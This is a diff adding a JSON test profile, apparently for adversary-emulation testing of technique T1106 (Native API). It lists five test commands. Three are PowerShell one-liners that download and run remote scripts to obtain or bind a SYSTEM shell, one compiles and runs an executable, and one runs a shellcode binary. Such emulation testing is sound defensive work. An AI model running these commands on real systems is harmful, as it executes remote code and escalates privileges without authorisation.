@@ -1,0 +1,59 @@
+{
+  "profile_id": "profile_t1106",
+  "name": "T1106: Native API",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1106.",
+  "technique_ids": [
+    "T1106"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1106",
+      "technique_name": "Native API",
+      "name": "Execution through API - CreateProcess",
+      "auto_generated_guid": "99be2089-c52d-4a4a-b5c3-261ee42c8b62",
+      "executor": "command_prompt",
+      "command": "C:\\Windows\\Microsoft.NET\\Framework\\v4.0.30319\\csc.exe /out:\"#{output_file}\" /target:exe \"#{source_file}\"\n%tmp%/T1106.exe\n"
+    },
+    {
+      "technique_id": "T1106",
+      "technique_name": "Native API",
+      "name": "WinPwn - Get SYSTEM shell - Pop System Shell using CreateProcess technique",
+      "auto_generated_guid": "ce4e76e6-de70-4392-9efe-b281fc2b4087",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/CreateProcess/Get-CreateProcessSystem.ps1')"
+    },
+    {
+      "technique_id": "T1106",
+      "technique_name": "Native API",
+      "name": "WinPwn - Get SYSTEM shell - Bind System Shell using CreateProcess technique",
+      "auto_generated_guid": "7ec5b74e-8289-4ff2-a162-b6f286a33abd",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/CreateProcess/Get-CreateProcessSystemBind.ps1')"
+    },
+    {
+      "technique_id": "T1106",
+      "technique_name": "Native API",
+      "name": "WinPwn - Get SYSTEM shell - Pop System Shell using NamedPipe Impersonation technique",
+      "auto_generated_guid": "e1f93a06-1649-4f07-89a8-f57279a7d60e",
+      "executor": "powershell",
+      "command": "iex(new-object net.webclient).downloadstring('https://raw.githubusercontent.com/S3cur3Th1sSh1t/Get-System-Techniques/master/NamedPipe/NamedPipeSystem.ps1')"
+    },
+    {
+      "technique_id": "T1106",
+      "technique_name": "Native API",
+      "name": "Run Shellcode via Syscall in Go",
+      "auto_generated_guid": "ae56083f-28d0-417d-84da-df4242da1f7c",
+      "executor": "powershell",
+      "command": "$PathToAtomicsFolder\\T1106\\bin\\x64\\syscall.exe -debug\n"
+    }
+  ]
+}
